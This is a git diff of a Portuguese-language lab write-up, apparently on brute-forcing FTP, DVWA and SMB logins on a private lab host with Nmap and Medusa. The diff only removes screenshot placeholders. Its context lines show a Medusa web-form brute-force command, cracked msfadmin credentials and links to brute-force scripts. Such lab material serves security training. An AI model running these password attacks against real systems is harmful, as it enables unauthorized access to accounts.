@@ -110,7 +110,6 @@ PORT    STATE SERVICE     VERSION
 445/tcp open  netbios-ssn Samba smbd 3.X - 4.X
 ```
 
-> 📸 Capture a saída do Nmap em `images/01-nmap.png`.
 
 ---
 
@@ -157,7 +156,6 @@ ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUC
 ```
 
 Script pronto: [`scripts/brute_ftp.sh`](scripts/brute_ftp.sh)
-> 📸 `images/02-medusa-ftp.png`
 
 ---
 
@@ -193,7 +191,6 @@ medusa -h 192.168.56.101 -u admin -P wordlists/senhas.txt -M web-form \
 > O módulo `web-form` varia entre versões do Medusa; se não estiver disponível, use a **Opção A**. Ambas demonstram o mesmo conceito.
 
 Script pronto: [`scripts/brute_dvwa.sh`](scripts/brute_dvwa.sh)
-> 📸 `images/03-dvwa-bruteforce.png`
 
 ---
 
@@ -225,7 +222,6 @@ ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [S
 ```
 
 Script pronto: [`scripts/brute_smb.sh`](scripts/brute_smb.sh)
-> 📸 `images/04-medusa-smb.png`
 
 ---
 
@@ -242,7 +238,6 @@ smbclient //192.168.56.101/tmp -U msfadmin
 
 # DVWA — fazer login no navegador com admin / password
 ```
-> 📸 `images/05-validacao.png`
 
 ---
 
